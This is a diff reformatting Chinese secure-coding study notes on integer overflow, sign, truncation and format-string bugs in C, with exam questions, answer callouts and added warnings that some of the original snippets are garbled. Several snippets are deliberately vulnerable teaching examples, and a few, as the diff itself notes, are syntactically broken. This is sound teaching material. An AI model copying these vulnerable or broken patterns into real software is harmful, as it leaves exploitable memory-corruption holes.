-if (OperandSize == 16) {
-DX:AX = AX * SRC; // 16位操作数存储在32位目的寄存器中
-} 
-else { // OperandSize == 32
-EDX:EAX = EAX * SRC; // 32位操作数存储在64位目的寄存器中
-}}
+    if (OperandSize == 16) {
+        DX:AX = AX * SRC; // 16位操作数存储在32位目的寄存器中
+    }
+    else { // OperandSize == 32
+        EDX:EAX = EAX * SRC; // 32位操作数存储在64位目的寄存器中
+    }
+}
 ~~~
+
+> [!warning]- 原稿待核验
+> 原稿的第一个 `else` 前缺少与首个 `if` 对应的右花括号。此处保留原稿的括号，按伪代码阅读。
 
 **5.3 进位标志和整数溢出标志**：如果需要高位来表示两个操作数的积，则进位标志和溢出标志都被置位；如果不需要高位（也就是说它们全为0），那么进位标志和溢出标志都被消除。
 
@@ -2692,47 +2815,52 @@ EDX:EAX = EAX * SRC; // 32位操作数存储在64位目的寄存器中
 
 **〔练习〕** 练习题：考填空
 
-~~~asm
-sc_product = sc1 * sc2; 
-movsx eax, byte ptr [sc1] 
-movsx ecx, byte ptr [sc2] 
-imul eax, ecx
-mov byte ptr [sc_product], al
-uc_product = uc1 * uc2; 
-movzx eax, byte ptr [uc1] 
-movzx ecx, byte ptr [uc2] 
-imul eax, ecx
-mov byte ptr [uc_product], al
-si_product = si1 * si2;
-ui_product = ui1 * ui2;
-mov eax, dword ptr [ui1]
-~~~
+`sc_product = sc1 * sc2;`
 
 ~~~asm
-imul eax, dword ptr [ui2] 
-mov dword ptr [ui_product], eax
+movsx  eax, byte ptr [sc1]
+movsx  ecx, byte ptr [sc2]
+imul   eax, ecx
+mov    byte ptr [sc_product], al
+~~~
+
+`uc_product = uc1 * uc2;`
+
+~~~asm
+movzx  eax, byte ptr [uc1]
+movzx  ecx, byte ptr [uc2]
+imul   eax, ecx
+mov    byte ptr [uc_product], al
+~~~
+
+`si_product = si1 * si2;`　`ui_product = ui1 * ui2;`
+
+~~~asm
+mov    eax, dword ptr [ui1]
+imul   eax, dword ptr [ui2]
+mov    dword ptr [ui_product], eax
 ~~~
 
 2. 带符号和无符号字符乘法(g++)
 
 不管char是否带符号，g++对char类型的整数都使用mul指令的字节形式。
 
+`sc_product = sc1 * sc2;`　`uc_product = uc1 * uc2;`
+
 ~~~asm
-sc_product = sc1 * sc2;
-uc_product = uc1 * uc2;
-movb -10(%ebp), %al
-mulb -9(%ebp)
-movb %al, -11(%ebp)
+movb   -10(%ebp), %al
+mulb   -9(%ebp)
+movb   %al, -11(%ebp)
 ~~~
 
 g++对单字长度的整型，则采用imul指令，不管该类型是否带符号。
 
+`si_product = si1 * si2;`　`ui_product = ui1 * ui2;`
+
 ~~~asm
-si_product = si1 * si2;
-ui_product = ui1 * ui2;
-movl -20(%ebp), %eax
-imull -24(%ebp), %eax
-movl %eax, -28(%ebp)
+movl   -20(%ebp), %eax
+imull  -24(%ebp), %eax
+movl   %eax, -28(%ebp)
 ~~~
 
 **5.4 〔考试〕 先验条件**：为了防止无符号整数相乘时发生溢出，可以检验A \* B \> MAX_INT，也就是A \> MAX_INT/B，但是除法的开销更大。
@@ -2766,38 +2894,47 @@ movl %eax, -28(%ebp)
 **6.3 带符号整数除法**
 
 ~~~asm
-mov eax, dword ptr [si_dividend] 
+mov    eax, dword ptr [si_dividend]
 cdq
-idiv eax, dword ptr [si_divisor] 
-si_quotient = si_dividend / si_divisor;
-mov dword ptr [si_quotient], eax
+idiv   eax, dword ptr [si_divisor]
+; si_quotient = si_dividend / si_divisor;
+mov    dword ptr [si_quotient], eax
 ~~~
 
 **6.4 无符号整数除法**
 
+`ui_quotient = ui1_dividend / ui_divisor;`
+
 ~~~asm
-ui_quotient = ui1_dividend / ui_divisor;
-mov eax, dword ptr [ui_dividend] 
-xor edx, edx 
-div eax, dword ptr [ui_divisor] 
-mov dword ptr [ui_quotient], eax
+mov    eax, dword ptr [ui_dividend]
+xor    edx, edx
+div    eax, dword ptr [ui_divisor]
+mov    dword ptr [ui_quotient], eax
 ~~~
 
 **〔练习〕** **6.5 先验条件**：可以通过检查分子是否为整型的最小值以及检查分母是否为-1来防止整型除法溢出的发生。当然，只要确保除数不为0，就可以保证不发生除零错误。
 
 ### 7. C++异常处理机制
 
-Sint operator /(signed int divisor) {_try { // 除法嵌入到一个_try块中return si / divisor;}_except(EXCEPTION_EXECUTE_HANDLER) {throw SintException(ARITHMETIC_整数溢出);// 如果除法发生错误, _except逻辑块被执行}}
+~~~cpp
+Sint operator /(signed int divisor) {
+    _try { // 除法嵌入到一个_try块中
+        return si / divisor;
+    } _except(EXCEPTION_EXECUTE_HANDLER) {
+        throw SintException(ARITHMETIC_整数溢出); // 如果除法发生错误, _except逻辑块被执行
+    }
+}
+~~~
 
 ~~~cpp
 Sint operator /(unsigned int divisor) {
-try {
-return ui / divisor;
+    try {
+        return ui / divisor;
+    }
+    catch (...) {
+        throw SintException(ARITHMETIC_integer);
+    }
 }
-catch (...) {
-throw 
-SintException(ARITHMETIC_integer);
-}}
 ~~~
 
 由于在Visual C++中C++异常是用结构化异常机制实现的，因此这种做法是可以的。
@@ -2805,15 +2942,15 @@ SintException(ARITHMETIC_integer);
 ### 8. Linux错误处理
 
 **8.1** 在Linux环境中，类似于除零错误这样的硬件异常是使用信号（signal）机制进行处理的。  
-**8.2** 如果源操作数（除数）为0，或者对于目的寄存器而言结果商值太大，系统将会产生一个SIGFPE（浮点异常）。为了防止程序在这种情况下非正常终止，可以像下面这样利用signal()函数安装一个信号处理器signal(SIGFPE,Sint::divide_error)
+**8.2** 如果源操作数（除数）为0，或者对于目的寄存器而言结果商值太大，系统将会产生一个SIGFPE（浮点异常）。为了防止程序在这种情况下非正常终止，可以像下面这样利用signal()函数安装一个信号处理器`signal(SIGFPE,Sint::divide_error)`
 
 **8.3 signal()调用接受两个参数**：信号值、信号处理器的地址。由于除零错误是当作故障处理，因此，其返回地址指向发生故障的指令。如果该信号处理器只是简单地返回。那么引起故障的指令以及该信号处理器就会披无限循环地交替调用了。为了解决这个问题，信号处理器抛出了一个能够被调用函数捕获的C++异常。
 
 ~~~cpp
 // 信号处理程序
-static void divide_error(int val){
-throw 
-SintException(ARITHMETIC_integer);}
+static void divide_error(int val) {
+    throw SintException(ARITHMETIC_integer);
+}
 ~~~
 
 ## 5.4 整数的漏洞
@@ -2832,24 +2969,26 @@ Integer整数溢出例子：
 
 ~~~cpp
 void getComment(unsigned int len, char *src) {
-unsigned int size;
-size = len - 2;
-char *comment = (char *)malloc(size + 1); 
-// 分配到0字节内存可以成功执行，一个极大的正整数0xffffffff
-memcpy(comment, src, size);
-return;
+    unsigned int size;
+    size = len - 2;
+    char *comment = (char *)malloc(size + 1);
+    // 分配到0字节内存可以成功执行，一个极大的正整数0xffffffff
+    memcpy(comment, src, size);
+    return;
 }
+
 int _tmain(int argc, _TCHAR* argv[]) {
-getComment(1, "Comment"); 
-return 0; 
+    getComment(1, "Comment");
+    return 0;
 }
 ~~~
 
-**〔考试〕** 分配到0字节内存的调用可以成功执行，由于size被声明为unsigned int，当执行size=len-2时，如果len的值小于2，那么len-2的结果将是一个负数。由于size被声明为unsigned int，它不能表示负数，此时会发生整数溢出。例如，如果len为1，len-2结果为-1。在无符号整数的表示中，-1会被转换为一个非常大的正数(具体值取决于size_t的位数)。
-
-malloc(size+1)会分配一个非常大的内存块，这可能会导致内存分配失败，因为系统没有足够的连续内存来满足这个请求。memcpy(comment，src，size)会尝试将src中的数据复制到comment中，由于size是一个错误的大值，这可能会导致访问越界，破坏其他内存区域的数据，引发程序崩溃。
-
-getComment(1, "Comment")：当图像注释的长度域的数值为1时可能会产生溢出。当getComment的参数len=1时，可能发生段错误（缓冲区溢出/内存访问越界），此时size=0xFFFFFFFF。
+> [!answer]- 原文解析
+> **〔考试〕** 分配到0字节内存的调用可以成功执行，由于size被声明为unsigned int，当执行size=len-2时，如果len的值小于2，那么len-2的结果将是一个负数。由于size被声明为unsigned int，它不能表示负数，此时会发生整数溢出。例如，如果len为1，len-2结果为-1。在无符号整数的表示中，-1会被转换为一个非常大的正数(具体值取决于size_t的位数)。
+>
+> malloc(size+1)会分配一个非常大的内存块，这可能会导致内存分配失败，因为系统没有足够的连续内存来满足这个请求。memcpy(comment，src，size)会尝试将src中的数据复制到comment中，由于size是一个错误的大值，这可能会导致访问越界，破坏其他内存区域的数据，引发程序崩溃。
+>
+> `getComment(1, "Comment")`：当图像注释的长度域的数值为1时可能会产生溢出。当getComment的参数len=1时，可能发生段错误（缓冲区溢出/内存访问越界），此时size=0xFFFFFFFF。
 
 ### 2. 内存分配例子
 
@@ -2859,10 +2998,10 @@ getComment(1, "Comment")：当图像注释的长度域的数值为1时可能会�
 
 **2.3 以下代码片断可能会产生漏洞**
 
-~~~cpp
-C: p = calloc(sizeof(element_t), count);
-C++: p = new ElementType[count];
-~~~
+| 语言 | 原例 |
+|---|---|
+| C: | `p = calloc(sizeof(element_t), count);` |
+| C++: | `p = new ElementType[count];` |
 
 **2.4 内存分配**
 
@@ -2878,80 +3017,85 @@ C++: p = new ElementType[count];
 
 ### 3. 符号错误例子
 
-**〔考试〕** 考试题：
+**〔考试〕考试题：**
 
 ~~~cpp
 # define BUFF_SIZE 10
-int main(int argc, char* argv[]){
-// 程序接受两个参数：将要被复制的字符串和它的长度
-int len; // len被声明为带符号整型
-char buf[BUFF_SIZE];
-len = atoi(argv[1]); // argv[1]也可以是一个负值
-if (len < BUFF_SIZE){ // 一个负值能够绕过该检测
-memcpy(buf, argv[2], len); // 值被认为是无符号的size_t类型
-}}
+
+int main(int argc, char* argv[]) {
+    // 程序接受两个参数：将要被复制的字符串和它的长度
+    int len; // len被声明为带符号整型
+    char buf[BUFF_SIZE];
+    len = atoi(argv[1]); // argv[1]也可以是一个负值
+    if (len < BUFF_SIZE) { // 一个负值能够绕过该检测
+        memcpy(buf, argv[2], len); // 值被认为是无符号的size_t类型
+    }
+}
 ~~~
 
-**〔考试〕** 变量len在第3行被声明为带符号整型，这就决定了它在第5行被赋值时可能会得到一个负值。负值可以绕过第6行的检查，因为小于设定的缓冲区（BUFF_SIZE）长度。在第7行对memcpy()的调用中，这个带符号整数被视作一个size_t类型的无符号整数。这就导致了一个符号错误，因为负的长度值(len)被解释为一个很大的正整数，从而导致缓冲区溢出。
+> [!answer]- 原文解析
+> **〔考试〕** 变量len在第3行被声明为带符号整型，这就决定了它在第5行被赋值时可能会得到一个负值。负值可以绕过第6行的检查，因为小于设定的缓冲区（BUFF_SIZE）长度。在第7行对memcpy()的调用中，这个带符号整数被视作一个size_t类型的无符号整数。这就导致了一个符号错误，因为负的长度值(len)被解释为一个很大的正整数，从而导致缓冲区溢出。
 
 这个漏洞可以通过限制整数len为一个有效值来避免：
 
-1. 加设一个更有效的范围校验以保证len的值在0到BUFF_SIZE之间（0\<len\<BUFF_SIZE）
+1. 加设一个更有效的范围校验以保证len的值在0到BUFF_SIZE之间（`0<len<BUFF_SIZE`）
 2. **声明为无符号整型**：消除在调用函数memcpy()时从带符号整型到无符号整型的转换、防止发生符号错误。
 
 ### 4. 截断：漏洞执行
 
-**〔练习〕** 练习题：整数截断导致缓冲区溢出
+**〔练习〕 练习题：整数截断导致缓冲区溢出**
 
 ~~~cpp
 bool func(char *name, long cbBuf) {
-// cbBuf用户初始化用于分配buf内存的bufSize
-unsigned short bufSize = cbBuf;
-char *buf = (char *)malloc(bufSize);
-if (buf) {
-memcpy(buf, name, cbBuf); 
-// cbBuf被声明为long用于设定memcpy()操作中的大小参
-if (buf) free(buf);
-return true;
-}
-return false;
+    // cbBuf用户初始化用于分配buf内存的bufSize
+    unsigned short bufSize = cbBuf;
+    char *buf = (char *)malloc(bufSize);
+    if (buf) {
+        memcpy(buf, name, cbBuf);
+        // cbBuf被声明为long用于设定memcpy()操作中的大小参
+        if (buf) free(buf);
+        return true;
+    }
+    return false;
 }
 ~~~
 
-**4.1** cbBuf被临时保存在了一个unsigned short bufsize中。不论是GCC还是Visucal C++，在基于IA-32的编译器上，unsigned short的最大值都是65535。而同一平台上signed long的最大值是2147483647。任何值位于65535和2147483647之间的cbBuf在进行赋值时都会发生截断错误。  
-**4.2** 当bufSize同时用于调用malloc()和memcpy()的时候，只会发生错误并不会产生漏洞。
-
-**〔练习〕** **4.3** 由于bufSize被用于分配缓冲区的大小，而cbBuf则是用来在调用函数memcpy()时指定大小，因此任何在1到2147418112(2147483647-65535)字节之间的buf值都会引起溢出。
-
-**4.4** 假设unsigned short的最大值为a，signed long的最大值是b。由于bufSize被用于分配缓冲区的大小，而cbBuf则是用来在调用函数memcpy()的指定大小，因此，任何在a+1到b字节之间的buf值都会引起溢出。
+> [!answer]- 原文解析
+> **4.1** cbBuf被临时保存在了一个unsigned short bufsize中。不论是GCC还是Visucal C++，在基于IA-32的编译器上，unsigned short的最大值都是65535。而同一平台上signed long的最大值是2147483647。任何值位于65535和2147483647之间的cbBuf在进行赋值时都会发生截断错误。  
+> **4.2** 当bufSize同时用于调用malloc()和memcpy()的时候，只会发生错误并不会产生漏洞。
+>
+> **〔练习〕** **4.3** 由于bufSize被用于分配缓冲区的大小，而cbBuf则是用来在调用函数memcpy()时指定大小，因此任何在1到2147418112(2147483647-65535)字节之间的buf值都会引起溢出。
+>
+> **4.4** 假设unsigned short的最大值为a，signed long的最大值是b。由于bufSize被用于分配缓冲区的大小，而cbBuf则是用来在调用函数memcpy()的指定大小，因此，任何在a+1到b字节之间的buf值都会引起溢出。
 
 ### 5. 非异常的整数逻辑错误
 
 **5.1** 许多可利用的软件缺陷并不完全需要一个异常条件(比如整数溢出)。  
 **5.2 负数索引**
 
-**5.3 〔考试〕** 考试题：
+**5.3 〔考试〕考试题：**
 
 ~~~cpp
 int *table = NULL;
-int insert_in_table(int pos, int value){
-if (!table) {
-table = (int *)malloc(sizeof(int) * 100);
-// 从堆中分配存储空间给数组
-}
-if (pos > 99) { // pos小于99
-return -1;
-}
-table[pos] = value; // value被插入数组的指定位置
-return 0;
+int insert_in_table(int pos, int value) {
+    if (!table) {
+        table = (int *)malloc(sizeof(int) * 100);
+        // 从堆中分配存储空间给数组
+    }
+    if (pos > 99) { // pos小于99
+        return -1;
+    }
+    table[pos] = value; // value被插入数组的指定位置
+    return 0;
 }
 ~~~
 
-如果pos是负值，value将被写入缓冲区pos\*4字节之前的位置
-
-**〔考试〕** 漏洞：对插入位置pos缺乏必要的范围检查，因此将会导致一个漏洞。因为pos开始时被声明为带符号整数，即传递到函数中的值可正可负。可以捕获下标越界的正值，但是负值却不会被捕获。
-
-可以通过在判断pos>99之前同时加入pos\<0的判断修复该漏洞。
+> [!answer]- 原文解析
+> 如果pos是负值，value将被写入缓冲区pos\*4字节之前的位置
+>
+> **〔考试〕** 漏洞：对插入位置pos缺乏必要的范围检查，因此将会导致一个漏洞。因为pos开始时被声明为带符号整数，即传递到函数中的值可正可负。可以捕获下标越界的正值，但是负值却不会被捕获。
+>
+> 可以通过在判断pos>99之前同时加入pos\<0的判断修复该漏洞。
 
 ### 6. 其他C99整数类型
 
@@ -2962,36 +3106,58 @@ return 0;
 
 **6.2 介绍案例**
 
-**〔考试〕** 考试题代码：指出存在问题
-
-未检查argc是否≥3，直接访问argv[1]和argv[2]存在空指针风险。
-
-未检查malloc返回值是否为NULL，可能导致对空指针写入数据而崩溃。
+**〔考试〕 考试题代码：指出存在问题**
 
 ~~~cpp
 int main(int argc, char *const *argv) {
-// 接受两个字符串类型的参数并且计算它们的总长度（加上结尾空字符占用的1个额外的字节）
-unsigned short int total;
-total = strlen(argv[1]) + strlen(argv[2]) + 1;
-char *buff = (char *) malloc(total);
-// 分配足够的内存来存储两个字符
-strcpy(buff, argv[1]);
-strcat(buff, argv[2]);
-// 首先将第一个参数复制到缓冲区中，然后将第二个参数连接在其尾部
+    // 接受两个字符串类型的参数并且计算它们的总长度（加上结尾空字符占用的1个额外的字节）
+    unsigned short int total;
+    total = strlen(argv[1]) + strlen(argv[2]) + 1;
+    char *buff = (char *) malloc(total);
+    // 分配足够的内存来存储两个字符
+    strcpy(buff, argv[1]);
+    strcat(buff, argv[2]);
+    // 首先将第一个参数复制到缓冲区中，然后将第二个参数连接在其尾部
 }
 ~~~
 
-漏洞：攻击者可能会提供两个总长度无法用unsigned short整数total表示的字符串做参数strlen()函数返回一个size_t类型，一个IA-32上的unsigned long int。因此，lengths+1的和是一个unsigned long int。分配给unsigned short int total时值必须被截断。一旦长度的总和大于结果类型的表示范围，它将会被截模截断。
-
-攻击者可能会提供两个总长度无法用unsigned short整数total表示的字符串做参数。这样，一旦长度的总和大于结果类型的表示范围，它将会被取模截断。举例来说，如果第一个参数的长度是65500个字符，第二个参数的长度是36个字符，那么它们的长度总和加1将是65537个字符。函数strlen()被定义成返回一个类型size_t的结果，通常就是一个unsigned long。由于65500和36都是unsigned long，三个值的和也必然是unsigned long。而将一个unsigned long赋值给一个unsigned short型的变量total，必然要进行降级操作。假设short是16位，则上述运算的结果是(65500+37)%65536=1。根据这个结果，函数malloc()能够成功地分配所需的字节（即1个），但是该分配为strcpy()和strcat()的执行创造了缓冲区溢出条件。
+> [!answer]- 原文解析
+> 未检查argc是否≥3，直接访问argv[1]和argv[2]存在空指针风险。
+>
+> 未检查malloc返回值是否为NULL，可能导致对空指针写入数据而崩溃。
+>
+> 漏洞：攻击者可能会提供两个总长度无法用unsigned short整数total表示的字符串做参数strlen()函数返回一个size_t类型，一个IA-32上的unsigned long int。因此，lengths+1的和是一个unsigned long int。分配给unsigned short int total时值必须被截断。一旦长度的总和大于结果类型的表示范围，它将会被截模截断。
+>
+> 攻击者可能会提供两个总长度无法用unsigned short整数total表示的字符串做参数。这样，一旦长度的总和大于结果类型的表示范围，它将会被取模截断。
+>
+> 举例来说，如果第一个参数的长度是65500个字符，第二个参数的长度是36个字符，那么它们的长度总和加1将是65537个字符。函数strlen()被定义成返回一个类型size_t的结果，通常就是一个unsigned long。
+>
+> 由于65500和36都是unsigned long，三个值的和也必然是unsigned long。而将一个unsigned long赋值给一个unsigned short型的变量total，必然要进行降级操作。
+>
+> 假设short是16位，则上述运算的结果是(65500+37)%65536=1。根据这个结果，函数malloc()能够成功地分配所需的字节（即1个），但是该分配为strcpy()和strcat()的执行创造了缓冲区溢出条件。
 
 ### 7. NetBSD例子
 
-**7.1** NetBSD 1.4.2及之前的版本中都使用了以下形式的整数范围检查：if(off>lensizeof(type-name)) goto error;这里的off和len都是带符号整型。
+**7.1** NetBSD 1.4.2及之前的版本中都使用了以下形式的整数范围检查：
+
+~~~c
+if(off>lensizeof(type-name)) goto error;
+~~~
+
+这里的off和len都是带符号整型。
+
+> [!warning]- 原稿待核验
+> 原文的 `lensizeof(type-name)` 疑有符号缺失，按原样保留。
 
 **7.2 〔考试〕 漏洞**：sizeof操作符返回的是一个无符号整型(size_t)，因此整数提升规则要求len-sizeof(类型名)。应该按照无符号整型计算，当len小于sizeof的返回值时：减法操作造成下溢并产生一个很大的正值，整数范围检查逻辑被绕过。
 
-**7.3 利用**：一种能够消除此类问题的替代形式的整数范围检查：if ((off+sizeof(type-name))>len) goto error;程序员仍然必须保证off的值在一个定义的范围之内，以确保加法操作不会导致溢出。
+**7.3 利用**：
+
+~~~c
+一种能够消除此类问题的替代形式的整数范围检查：if ((off+sizeof(type-name))>len) goto error;
+~~~
+
+程序员仍然必须保证off的值在一个定义的范围之内，以确保加法操作不会导致溢出。
 
 ## 5.5 缓解策略
 
@@ -3001,23 +3167,26 @@ strcat(buff, argv[2]);
 
 **1.2** 以Ada为例，允许使用range关键字来声明对派生类型的范围约束type day is new INTEGER range 1..31;范围约束会被语言运行时强制执行，C和C++在强制类型安全性方面并不擅长。
 
-**〔练习〕** 练习题：
+**〔练习〕练习题：**
 
 ~~~cpp
 #define BUFF_SIZE 10
-int main(int argc, char* argv[]){
-unsigned int len; // 隐式类型俭查是将len声明为无符号整数而实现的
-char buf[BUFF_SIZE];
-len = atoi(argv[1]);
-if ((0  <len)&&(len < BUFF_SIZE)){ // 显式范围检查数组的上下界
+
+int main(int argc, char* argv[]) {
+    unsigned int len; // 隐式类型俭查是将len声明为无符号整数而实现的
+    char buf[BUFF_SIZE];
+    len = atoi(argv[1]);
+    if ((0 < len) && (len < BUFF_SIZE)) { // 显式范围检查数组的上下界
+        memcpy(buf, argv[2], len);
+    }
+    else
+        printf(“too much data\n");
+}
+}
 ~~~
 
-~~~cpp
-memcpy(buf, argv[2], len);}
-else
-printf(“too much data\n");
-}}
-~~~
+> [!warning]- 原稿待核验
+> 原稿末尾的右花括号数量与前文不匹配，且字符串引号不成对。此处仅整理缩进，未增删括号或替换引号。
 
 **〔练习〕** 当len ≥ BUFF_SIZE时，可以绕过范围检测导致缓冲区溢出错误，可以通过使用strncpy函数避免。
 
@@ -3043,8 +3212,8 @@ printf(“too much data\n");
 
 ~~~cpp
 int main() {
-int b = 0, c = 0;
-short a = b + c; // C4244
+    int b = 0, c = 0;
+    short a = b + c; // C4244
 }
 ~~~
 
@@ -3062,7 +3231,15 @@ gcc和g++编译器都包含一个-ftrapv的编译选项，该选项对检测运�
 ### 8. 加带符号的整数
 
 ~~~cpp
-Wtype __addvsi3 (Wtype a, Wtype b) {// gcc运行时系统的一个函数，用于检测带符号16位整数加操作导致的溢出。const Wtype w = a + b;if (b >= 0 ? w < a : w > a)// 加操作被执行，结果与操作数相比较以判断是否发生了溢出。abort();// abort()被调用，如果b非负且w<a，b为负数并且w>a。return w;}
+Wtype __addvsi3 (Wtype a, Wtype b) {
+    // gcc运行时系统的一个函数，用于检测带符号16位整数加操作导致的溢出。
+    const Wtype w = a + b;
+
+    if (b >= 0 ? w < a : w > a) // 加操作被执行，结果与操作数相比较以判断是否发生了溢出。
+        abort(); // abort()被调用，如果b非负且w<a，b为负数并且w>a。
+
+    return w;
+}
 ~~~
 
 ### 9. 安全的整数操作
@@ -3073,34 +3250,38 @@ Wtype __addvsi3 (Wtype a, Wtype b) {// gcc运行时系统的一个函数，用�
 
 ### 10. 无符号的加函数
 
-~~~asm
+~~~cpp
 in bool UAdd(size_t a, size_t b, size_t *r) {
-asm {
-mov eax, dword ptr [a] 
-add eax, dword ptr [b] 
-mov ecx, dword ptr [r] 
-mov dword ptr [ecx], eax 
-jc short j1
-mov al, 1 // 1 is success
-jmp short j2
-j1:
-xor al, al // 0 is failure
-j2:
-};
+    asm {
+        mov eax, dword ptr [a]
+        add eax, dword ptr [b]
+        mov ecx, dword ptr [r]
+        mov dword ptr [ecx], eax
+        jc short j1
+        mov al, 1 // 1 is success
+        jmp short j2
+    j1:
+        xor al, al // 0 is failure
+    j2:
+    };
 }
+
 int main(int argc, char *const *argv) {
-unsigned int total;
-if (UAdd(strlen(argv[1]), 1, &total) &&
-Uadd(total, strlen(argv[2]), &total)) {
-// 调用函数UAdd()来计算两个字符串长度的总和时，使用了适当的错误检查机制
-char *buff = (char *)malloc(total);
-strcpy(buff, argv[1]);
-strcat(buff, argv[2]);
-} else {
-abort();
-}
+    unsigned int total;
+    if (UAdd(strlen(argv[1]), 1, &total) &&
+        Uadd(total, strlen(argv[2]), &total)) {
+        // 调用函数UAdd()来计算两个字符串长度的总和时，使用了适当的错误检查机制
+        char *buff = (char *)malloc(total);
+        strcpy(buff, argv[1]);
+        strcat(buff, argv[2]);
+    } else {
+        abort();
+    }
 }
 ~~~
+
+> [!warning]- 原稿待核验
+> 原稿中的 `in bool`、`UAdd` 和 `Uadd` 照录，函数名大小写及声明写法待核验。
 
 ### 11. SafeInt类
 
@@ -3108,19 +3289,18 @@ abort();
 
 ~~~cpp
 int main(int argc, char *const *argv) {
-try{
-SafeInt<unsigned long> s1(strlen(argv[1]));
-// 变量s1和s2分别被声明为Safelnt类型
-SafeInt<unsigned long> s2(strlen(argv[2]));
-char *buff = (char *) malloc(s1 + s2 + 1);
-strcpy(buff, argv[1]);
-strcat(buff, argv[2]);
-}
-catch(SafeIntException err) {
-// 调用+操作符时，使用的是Safelnt类提供的安全版本的＋操作符。这个安全版本的操作符保证，倘若结果无效则抛出一个
-异常
-abort();
-}
+    try{
+        SafeInt<unsigned long> s1(strlen(argv[1]));
+        // 变量s1和s2分别被声明为Safelnt类型
+        SafeInt<unsigned long> s2(strlen(argv[2]));
+        char *buff = (char *) malloc(s1 + s2 + 1);
+        strcpy(buff, argv[1]);
+        strcat(buff, argv[2]);
+    }
+    catch (SafeIntException err) {
+        // 调用+操作符时，使用的是Safelnt类提供的安全版本的＋操作符。这个安全版本的操作符保证，倘若结果无效则抛出一个异常
+        abort();
+    }
 }
 ~~~
 
@@ -3137,17 +3317,24 @@ abort();
 **12.1 什么时候使用**：让输入可能被不确定来源所影响的所有整数操作都使用一个安全整数，比如结构大小、分配的结构的个数
 
 ~~~cpp
-void* CreateStructs(int StructSize, int HowMany) {// 函数有两个参数，一个指定了给定结构的大小，一个指定了由非可信来源所能操纵的、应分配的结构的个数．这两个值的乘积决定了所分配的内存大小SafeInt<unsigned long> s(StructSize);s *= HowMany; // 乘法操作很容易引起整型变量的溢出，同时也为缓冲区溢出提供了机会return malloc(s.Value());}
+void* CreateStructs(int StructSize, int HowMany) {
+    // 函数有两个参数，一个指定了给定结构的大小，一个指定了由非可信来源所能操纵的、应分配的结构的个数．这两个值的乘积决定了所分配的内存大小
+
+    SafeInt<unsigned long> s(StructSize);
+    s *= HowMany; // 乘法操作很容易引起整型变量的溢出，同时也为缓冲区溢出提供了机会
+
+    return malloc(s.Value());
+}
 ~~~
 
 **12.2 什么时候不使用**：不需要使用安全整数进行操作。被紧密控制的循环、变量不受外部影响。
 
 ~~~cpp
-void foo(){
-char a[INT_MAX];
-int i;
-for (i = 0; i < INT_MAX; i++)
-a[i] = '\0';
+void foo() {
+    char a[INT_MAX];
+    int i;
+    for (i = 0; i < INT_MAX; i++)
+        a[i] = '\0';
 }
 ~~~
 
@@ -3196,17 +3383,20 @@ a[i] = '\0';
 ~~~cpp
 #include <stdio.h>
 #include <string.h>
-void usage(char *pname) { 
-// pname的运行时值将替换格式字符串中的%d从而构造用法usage字符串
-char usageStr[1024];
-snprintf(usageStr, 1024,"Usage: %s <target>\n",pname); 
-// 调用printf()函数输出usage信息
-printf(usageStr); }
+
+void usage(char *pname) {
+    // pname的运行时值将替换格式字符串中的%d从而构造用法usage字符串
+    char usageStr[1024];
+    snprintf(usageStr, 1024, "Usage: %s <target>\n", pname);
+    // 调用printf()函数输出usage信息
+    printf(usageStr); }
+
 int main(int argc, char * argv[]) {
-if (argc < 2) {
-usage(argv[0]); 
-// 程序的实际名字由用户输入（argv[0]）并作为参数传递给usage()函数
-exit(-1); }}
+    if (argc < 2) {
+        usage(argv[0]);
+        // 程序的实际名字由用户输入（argv[0]）并作为参数传递给usage()函数
+        exit(-1); }
+}
 ~~~
 
 ## 6.2 变参函数
@@ -3215,44 +3405,47 @@ exit(-1); }}
 
 ### 1. ANSI C标准参数
 
-**1.1** 在ANSI C的标准参数方式（也称为stdargs）中，变参函数是通过使用一个部分参数列表后跟一个省略号进行声明的。若要调用一个变参函数，仅需指定该次调用中所需数目的参数即可：average(3,5,8,-1);  
+**1.1** 在ANSI C的标准参数方式（也称为stdargs）中，变参函数是通过使用一个部分参数列表后跟一个省略号进行声明的。若要调用一个变参函数，仅需指定该次调用中所需数目的参数即可：`average(3,5,8,-1);`  
 **1.2 使用stdargs实现average()函数**
 
-**〔练习〕** 练习题：
+**〔练习〕练习题：**
 
 ~~~cpp
 int average(int first, ...) {
-int count = 0, sum = 0, i = first;
-va_list marker;
-va_start(marker, first);
-~~~
+    int count = 0, sum = 0, i = first;
+    va_list marker;
+    va_start(marker, first);
 
-~~~cpp
-while (i != -1) {
-sum += i;
-count++;
-i = va_arg(marker, int);
-}
-va_end(marker); 
-return(sum ? (sum / count) : 0);
+    while (i != -1) {
+        sum += i;
+        count++;
+        i = va_arg(marker, int);
+    }
+
+    va_end(marker);
+    return(sum ? (sum / count) : 0);
 }
 ~~~
 
 **1.3** 变参函数average()接受一个独立的定参，其后跟着一个变参列表。对该变参列表中的参数不会执行任何类型检查。省略号之前通常有一个或多个定参，而省略号则必须出现在参数列表的最后。  
-**1.4** ANSI C为了实现变参函数所提供的宏，va_start(), va_arg()和va_end()的定义。这些定义在头文件stdarg.h中的宏，全部作用于va_list数据类型以及使用va_list类型声明的参数列表之上。
+**1.4** ANSI C为了实现变参函数所提供的宏，`va_start()`, `va_arg()`和`va_end()`的定义。这些定义在头文件`stdarg.h`中的宏，全部作用于`va_list`数据类型以及使用`va_list`类型声明的参数列表之上。
 
 ### 2. 可变参数宏定义示例
 
 ~~~cpp
 #define _ADDRESSOF(v) (&(v))
 #define _INTSIZEOF(n) \
-((sizeof(n)+sizeof(int)-1) & ~(sizeof(int)-1))
+    ((sizeof(n)+sizeof(int)-1) & ~(sizeof(int)-1))
+
 typedef char *va_list; // 变量maker被声明为va_list类型
-#define va_start(ap,v) 
-// 在使用变量marker之前，首先必须调用va_start()对它进行初始化
-// 调用了va_start()并且传递参数marker以及最后一个定参（first）
-(ap=(va_list)_ADDRESSOF(v)+_INTSIZEOF(v))
+
+#define va_start(ap,v)
+    // 在使用变量marker之前，首先必须调用va_start()对它进行初始化
+    // 调用了va_start()并且传递参数marker以及最后一个定参（first）
+    (ap = (va_list)_ADDRESSOF(v)+_INTSIZEOF(v))
+
 #define va_arg(ap,t) (*(t *)((ap+=_INTSIZEOF(t))-_INTSIZEOF(t)))
+
 #define va_end(ap) (ap = (va_list)0)
 ~~~
 
@@ -3301,15 +3494,15 @@ typedef char *va_list; // 变量maker被声明为va_list类型
 
 ~~~cpp
 int average(va_alist) va_dcl {
-int i, count, sum;
-va_list marker;
-// Unix System V的宏（定义于varargs.h中）的运作方式稍微不同于ANSI标准参数
-va_start(marker); 
-for (sum = count = 0; 
